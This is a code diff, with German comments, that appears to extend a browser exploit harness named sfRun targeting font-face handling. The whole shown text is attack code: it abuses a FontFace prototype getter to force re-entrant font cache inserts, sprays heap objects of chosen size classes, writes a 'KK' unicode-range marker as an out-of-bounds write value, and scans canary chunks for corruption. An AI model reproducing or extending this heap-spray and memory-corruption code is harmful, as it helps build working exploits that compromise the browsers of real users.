+  var shape = cfg.shape || "default";
+  var rangeMarker = cfg.markerRange ? 0x4B4B : 0;   // "KK" - Marker fuer den P45-Range-Bounds-Write
+  var insN = (typeof cfg.ins === "number" && cfg.ins > 0) ? cfg.ins : 5;   // Inserts im Fenster (5 = kein 8->16-Expand)
+  var classFilter = (cfg.classes && cfg.classes.length !== undefined) ? cfg.classes : null;   // z.B. [] = kein Spray, [768] = nur eine Klasse
+  var mode = cfg.mode || "same";   // same = Insert ins Range-Face, other = Insert in fremdes Face, read = kein Insert
+  var otherCv = null, otherCx = null;
   var out = { ts: new Date().toISOString(), phase: "init", mode: cfg.mode || "reclaim", family: null,
               local: null, getterRuns: 0, sprayed: 0, clobbered: [], control: null, errs: [] };
   var _waiters = [];
@@ -13151,7 +13486,7 @@ function sfRun(cfg){
     }
     var fam = "sfam_" + Date.now().toString(36);
     out.family = fam;
-    var ff = new FontFace(fam, 'local("' + local + '")');
+    var ff = new FontFace(fam, 'local("' + local + '")', rangeMarker ? { unicodeRange: "U+" + rangeMarker.toString(16) } : undefined);
     try { document.fonts.add(ff); } catch(e) { out.errs.push("fonts.add: " + (e && e.message || e)); }   // FontFaceSet -> CSSFontFaceSet -> CSSSegmentedFontFace
     var bag = [], busy = false, armed = true;
     var proto = FontFace.prototype;
@@ -13160,18 +13495,41 @@ function sfRun(cfg){
       if (!armed || busy) return undefined;
       armed = false;            // fire-once: auch sequenzielle Mehrfach-Aufloesungen sind no-op
       busy = true; out.getterRuns++;
+      bx("sf enter", { runs: out.getterRuns });
       try {
         // keyCount startet bei 1 (10px); sechs Inserts -> expand 8->16 beim 6. Insert.
-        for (var sz = 11; sz <= 15; sz++) { cx.font = sz + 'px "' + fam + '"'; cx.measureText("a"); }
+        for (var sz = 11; sz <= 10 + insN; sz++) {
+          if (mode === "read") { cx.measureText(rangeMarker ? "K" : "a"); continue; }   // gleiche Font, kein neuer Key
+          if (mode === "other") {                                                       // Insert in fremdes Face ohne Range
+            if (!otherCx) { otherCv = document.createElement("canvas"); otherCv.width = 8; otherCv.height = 8; otherCx = otherCv.getContext("2d"); }
+            otherCx.font = sz + 'px sans-serif'; otherCx.measureText("a");
+            continue;
+          }
+          cx.font = sz + 'px "' + fam + '"'; try { if (window.KLT) window.KLT.stage("sf:m" + sz); } catch(_){}; cx.measureText(rangeMarker ? "K" : "a"); try { if (window.KLT) window.KLT.stage("sf:m" + sz + "ok"); } catch(_){}
+        }
+        if (shape === "range-validate") {
+          // In-Range vs. Out-of-Range: die Range-Validierung laeuft pro Zeichen ueber die
+          // Face-Ranges; viele Code-Points zwingen sie durch mehr Eintraege im selben Fenster.
+          out.shapeWidths = {};
+          var cases = [["inRange", "a"], ["latinExt", "\u00e4\u00f6\u00fc\u00df"], ["surrogate", "\ud840\udc00"], ["highPlane", "\udbff\udfff"], ["longMixed", new Array(129).join("a") + "\ud840\udc00\uffff"]];
+          for (var ci3 = 0; ci3 < cases.length; ci3++) {
+            try { out.shapeWidths[cases[ci3][0]] = cx.measureText(cases[ci3][1]).width; }
+            catch(e) { out.shapeWidths[cases[ci3][0]] = "ERR:" + (e && e.name); }
+          }
+        }
         if (out.mode === "reclaim") {
-          for (var ci = 0; ci < SF_CLASSES.length; ci++)
+          for (var ci = 0; ci < SF_CLASSES.length; ci++) {
+            if (classFilter && classFilter.indexOf(SF_CLASSES[ci]) < 0) continue;
             for (var off = 8; off <= 24; off += 8)
               for (var pp = 0; pp < perLen; pp++) bag.push({ cls: SF_CLASSES[ci], s: sfZero(SF_CLASSES[ci] - off) });
+          }
           out.sprayed = bag.length;
           bx("sf spray", { n: bag.length, runs: out.getterRuns });   // vor einem moeglichen Kollaps
         } else {
           bx("sf canary pre", { runs: out.getterRuns });
         }
+        // P45: Range-Bounds als Write-Wert - erst NACH dem Spray, damit die Canary-Chunks stehen.
+        if (rangeMarker && !cfg.skipK) { cx.font = '11px "' + fam + '"'; cx.measureText("K"); cx.measureText("KK"); }
       } catch(e) { out.errs.push("then: " + (e && e.message || e)); }
       finally { busy = false; }
       return undefined;                                        // kein thenable Job
@@ -13197,7 +13555,7 @@ function sfRun(cfg){
     var ctrl = [];
     for (var cj = 0; cj < SF_CLASSES.length; cj++) ctrl.push({ cls: SF_CLASSES[cj], s: sfZero(SF_CLASSES[cj] - 16) });
     if (out.mode === "reclaim") out.control = sfScan(ctrl).length === 0 ? "clean" : "dirty";
-    bx("sf done", { local: local, sprayed: out.sprayed, runs: out.getterRuns, clobbered: out.clobbered.slice(0, 8), control: out.control, errs: out.errs });
+    bx("sf done", { local: local, sprayed: out.sprayed, runs: out.getterRuns, clobbered: out.clobbered.slice(0, 8), control: out.control, shape: shape, shapeWidths: out.shapeWidths, rangeMarker: rangeMarker, errs: out.errs });
     try { if (window.appendTerm) appendTerm("[SF] done local=" + local + " sprayed=" + out.sprayed + " clobbered=" + out.clobbered.length + " control=" + out.control, true); } catch(_){}
     try { if (window.KLT) window.KLT.end("sf-fontranges", "sfRun"); } catch(_){}
     slog("sfRun done local=" + local + " sprayed=" + out.sprayed + " clobbered=" + out.clobbered.length);
